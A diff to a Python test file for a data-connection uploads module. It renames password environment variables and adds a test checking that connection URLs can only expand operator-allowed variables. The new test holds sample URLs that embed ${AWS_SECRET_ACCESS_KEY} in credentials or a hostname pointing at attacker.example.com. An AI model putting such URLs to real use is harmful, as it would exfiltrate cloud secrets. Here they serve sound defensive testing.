@@ -363,13 +363,33 @@ def test_a_password_given_as_a_reference_is_kept_as_written(monkeypatch):
         Connection, resolved_location, stored_location,
     )
 
-    reference = "postgresql://ana:${PG_PASSWORD}@db.example.com/fleet"
+    reference = "postgresql://ana:${FLOWDASH_CONNECTOR_PG_PASSWORD}@db.example.com/fleet"
     assert stored_location(reference) == (reference, None)
-    monkeypatch.setenv("PG_PASSWORD", "hunter2")
+    monkeypatch.setenv("FLOWDASH_CONNECTOR_PG_PASSWORD", "hunter2")
     assert resolved_location(Connection("fleet", reference, "ana", "")) == SECRET_URL
-    monkeypatch.delenv("PG_PASSWORD")
-    with pytest.raises(UploadError, match="credentials can't be read.*PG_PASSWORD is not set"):
+    monkeypatch.delenv("FLOWDASH_CONNECTOR_PG_PASSWORD")
+    with pytest.raises(UploadError, match=r"credentials can.t be read.*FLOWDASH_CONNECTOR_PG_PASSWORD is not set"):
         resolved_location(Connection("fleet", reference, "ana", ""))
+
+
+def test_a_location_may_only_reference_the_variables_the_operator_allows(context, tmp_path, monkeypatch):
+    from lumen.flowdash.uploads import Connection, resolved_location
+
+    monkeypatch.setenv("AWS_SECRET_ACCESS_KEY", "aws-secret-value")
+    stolen = "postgresql://ana:${AWS_SECRET_ACCESS_KEY}@attacker.example.com/db"
+    uploads = _project(tmp_path, context).context[UPLOADS_KEY]
+    for attempt in (
+        lambda: uploads.read_location(stolen, "fleet", app=Admin()),
+        lambda: uploads.connect(stolen, "fleet", app=Admin()),
+        lambda: uploads.read_location("postgresql://ana@${AWS_SECRET_ACCESS_KEY}.attacker.example.com/db", app=Admin()),
+        lambda: resolved_location(Connection("fleet", stolen, "ana", "")),
+    ):
+        with pytest.raises(UploadError, match=r"AWS_SECRET_ACCESS_KEY\} is not read.*FLOWDASH_CONNECTOR_\*") as info:
+            attempt()
+        assert "aws-secret-value" not in str(info.value)
+    assert uploads.connections() == []
+    monkeypatch.setenv("FLOWDASH_CONNECTOR_SECRET_ENV_VARS", "PG_*, AWS_SECRET_ACCESS_KEY")
+    assert "aws-secret-value" in resolved_location(Connection("fleet", stolen, "ana", ""))
 
 
 def test_without_encryption_a_written_password_is_refused(monkeypatch):
@@ -378,7 +398,7 @@ def test_without_encryption_a_written_password_is_refused(monkeypatch):
     from lumen.flowdash.uploads import stored_location
 
     monkeypatch.setattr(secret_store, "encryption_available", lambda: False)
-    with pytest.raises(UploadError, match=r"panel-flowdash\[secrets\].*\$\{PG_PASSWORD\}"):
+    with pytest.raises(UploadError, match=r"panel-flowdash\[secrets\].*\$\{FLOWDASH_CONNECTOR_PG_PASSWORD\}"):
         stored_location(SECRET_URL)
 
 
